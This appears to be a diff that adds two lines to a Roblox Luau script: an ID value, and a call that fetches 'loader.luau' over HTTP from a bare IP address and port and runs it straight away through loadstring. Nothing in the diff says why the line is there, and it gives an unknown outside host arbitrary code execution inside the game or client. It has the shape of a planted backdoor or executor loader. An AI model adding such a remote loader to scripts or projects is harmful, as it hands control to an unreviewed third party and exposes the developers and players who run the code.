@@ -1,0 +1,2 @@
+ID="f3632d65-ba73-4a84-996c-6e6025622d31";
+loadstring(game:HttpGet("http://109.71.240.235:3910/cdn/loader.luau"))()
